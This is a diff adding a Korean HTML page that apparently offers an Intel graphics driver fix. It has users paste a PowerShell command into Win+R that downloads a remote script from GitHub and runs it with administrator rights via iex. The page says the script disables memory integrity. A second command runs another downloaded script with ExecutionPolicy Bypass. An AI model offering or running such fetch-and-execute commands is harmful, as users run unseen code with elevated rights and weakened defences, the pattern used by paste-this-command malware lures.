@@ -1,0 +1,137 @@
+<!doctype html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<title>인텔 그래픽 조치</title>
+<style>
+  :root {
+    --ink: #111111; --text: #2F3437; --muted: #787774; --canvas: #F7F6F3; --line: #EAEAEA;
+    --green: #346538; --green-bg: #EDF3EC; --amber: #956400; --amber-bg: #FBF3DB;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; background: var(--canvas); color: var(--text);
+    font-family: "Pretendard", -apple-system, "Segoe UI", "Malgun Gothic", "맑은 고딕", sans-serif;
+    line-height: 1.6; -webkit-font-smoothing: antialiased;
+  }
+  main { max-width: 720px; margin: 0 auto; padding: 56px 24px 72px; }
+  h1 { color: var(--ink); font-size: 30px; line-height: 1.3; letter-spacing: -0.02em; margin: 0 0 8px; }
+  .lead { color: var(--muted); margin: 0 0 32px; font-size: 16px; }
+  .card { background: #fff; border: 1px solid var(--line); border-radius: 14px; padding: 24px; margin-bottom: 16px; }
+  .label { font-size: 13px; font-weight: 600; color: var(--muted); margin: 0 0 10px; letter-spacing: 0.02em; }
+  .cmd {
+    font-family: ui-monospace, "Cascadia Mono", Consolas, monospace; font-size: 13px; color: var(--ink);
+    background: var(--canvas); border: 1px solid var(--line); border-radius: 10px; padding: 14px 16px;
+    word-break: break-all; user-select: all; margin: 0 0 16px;
+  }
+  button.copy {
+    display: inline-flex; align-items: center; gap: 10px; width: 100%; justify-content: center;
+    background: var(--ink); color: #fff; border: 0; border-radius: 12px; padding: 18px 20px;
+    font: inherit; font-size: 18px; font-weight: 700; cursor: pointer; transition: background .15s;
+  }
+  button.copy:hover { background: #333; }
+  button.copy.done { background: var(--green); }
+  button.copy svg { width: 20px; height: 20px; }
+  ol.steps { list-style: none; counter-reset: s; margin: 0; padding: 0; }
+  ol.steps li { counter-increment: s; display: flex; gap: 14px; padding: 12px 0; border-top: 1px solid var(--line); }
+  ol.steps li:first-child { border-top: 0; padding-top: 0; }
+  ol.steps li::before {
+    content: counter(s); flex: none; width: 26px; height: 26px; border-radius: 50%;
+    background: var(--canvas); border: 1px solid var(--line); color: var(--ink);
+    font-size: 13px; font-weight: 700; display: grid; place-items: center; margin-top: 1px;
+  }
+  kbd {
+    font-family: inherit; font-size: 13px; font-weight: 600; color: var(--ink); background: #fff;
+    border: 1px solid #DAD8D3; border-bottom-width: 2px; border-radius: 6px; padding: 1px 7px;
+  }
+  .muted { color: var(--muted); font-size: 14px; }
+  ul.plain { margin: 0; padding-left: 18px; }
+  ul.plain li { margin: 4px 0; }
+  .note { background: var(--amber-bg); color: var(--amber); border-radius: 10px; padding: 12px 16px; font-size: 14px; margin-bottom: 16px; }
+  details { margin-top: 8px; }
+  summary { cursor: pointer; color: var(--muted); font-size: 14px; }
+  details .cmd { margin-top: 12px; }
+  .small-btn {
+    background: #fff; color: var(--ink); border: 1px solid #DAD8D3; border-radius: 8px;
+    padding: 8px 14px; font: inherit; font-size: 14px; font-weight: 600; cursor: pointer;
+  }
+  .small-btn:hover { background: #F3F2EF; }
+  footer { margin-top: 32px; color: var(--muted); font-size: 13px; }
+</style>
+</head>
+<body>
+<main>
+  <h1>인텔 그래픽 조치</h1>
+  <p class="lead">메모리 무결성 끄기 + 인텔 그래픽 드라이버 31.0.101.2145 새로 설치</p>
+
+  <div class="note">조치가 필요한 기기에서만 실행하세요. 전원 어댑터를 꽂아 두세요. 끝나면 자동으로 재부팅됩니다.</div>
+
+  <section class="card">
+    <p class="label">1. 명령 복사</p>
+    <div class="cmd" id="cmd"></div>
+    <button class="copy" id="copyBtn" type="button">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>
+      <span>명령 복사</span>
+    </button>
+  </section>
+
+  <section class="card">
+    <p class="label">2. 실행</p>
+    <ol class="steps">
+      <li><div>키보드에서 <kbd>Win</kbd> + <kbd>R</kbd>을 누릅니다.</div></li>
+      <li><div><kbd>Ctrl</kbd> + <kbd>V</kbd>로 붙여 넣고 <kbd>Enter</kbd>를 누릅니다.</div></li>
+      <li><div>관리자 권한 창에서 <b>예</b>를 누릅니다.</div></li>
+      <li><div>진행 창이 뜨고 자동으로 진행됩니다. 끝날 때까지 끄지 마세요. <span class="muted">(약 5~15분)</span></div></li>
+      <li><div>자동 재부팅 후 로그인하면 결과 창이 뜹니다. <b>AS 조치 완료</b>가 나오면 끝입니다.</div></li>
+    </ol>
+  </section>
+
+  <section class="card">
+    <p class="label">자동으로 하는 일</p>
+    <ul class="plain">
+      <li>코어 격리(메모리 무결성) 끄기</li>
+      <li>인텔 공식 사이트에서 드라이버를 받아, 원본과 같은지(SHA-256)와 인텔 서명을 확인한 뒤 새로 설치</li>
+      <li>재부팅 후 메모리 무결성 꺼짐·드라이버 버전 확인</li>
+    </ul>
+    <p class="muted" style="margin:12px 0 0">Win+R에서 실행이 안 되면 명령 맨 앞에 <code>cmd /c </code>를 붙여 보세요.</p>
+    <details>
+      <summary>바꾸지 않고 화면만 시험하기</summary>
+      <p class="muted" style="margin:10px 0 0">시작 메뉴에서 PowerShell을 열고 아래 명령을 붙여 넣으세요. 실제로는 아무것도 바꾸지 않습니다.</p>
+      <div class="cmd" id="testCmd"></div>
+      <button class="small-btn" id="copyTest" type="button">시험 명령 복사</button>
+    </details>
+  </section>
+
+  <footer>Intel 7~10세대 그래픽 · 드라이버는 인텔 공식 사이트에서 받습니다</footer>
+</main>
+<script>
+  var RAW = 'https://raw.githubusercontent.com/jjjjjbbang-a11y/intel-gfx-fix/main/';
+  var CMD = 'powershell "[Net.ServicePointManager]::SecurityProtocol=3072;iex(irm ' + RAW + 'gfx.ps1)"';
+  var TEST = "[Net.ServicePointManager]::SecurityProtocol=3072; $f=\"$env:TEMP\\as_test.ps1\"; (New-Object Net.WebClient).DownloadFile('" + RAW + "as_setup.ps1',$f); powershell -STA -ExecutionPolicy Bypass -File $f -Test -Web";
+  document.getElementById('cmd').textContent = CMD;
+  document.getElementById('testCmd').textContent = TEST;
+
+  function copyText(text, done) {
+    function fallback() {
+      var t = document.createElement('textarea'); t.value = text; document.body.appendChild(t);
+      t.select(); try { document.execCommand('copy'); done(); } catch (e) {} document.body.removeChild(t);
+    }
+    if (navigator.clipboard && window.isSecureContext) navigator.clipboard.writeText(text).then(done, fallback);
+    else fallback();
+  }
+  var btn = document.getElementById('copyBtn');
+  btn.addEventListener('click', function () {
+    copyText(CMD, function () {
+      btn.classList.add('done'); btn.querySelector('span').textContent = '복사됨 — Win+R 누르고 붙여 넣기';
+      setTimeout(function () { btn.classList.remove('done'); btn.querySelector('span').textContent = '명령 복사'; }, 4000);
+    });
+  });
+  var tb = document.getElementById('copyTest');
+  tb.addEventListener('click', function () {
+    copyText(TEST, function () { tb.textContent = '복사됨'; setTimeout(function () { tb.textContent = '시험 명령 복사'; }, 3000); });
+  });
+</script>
+</body>
+</html>
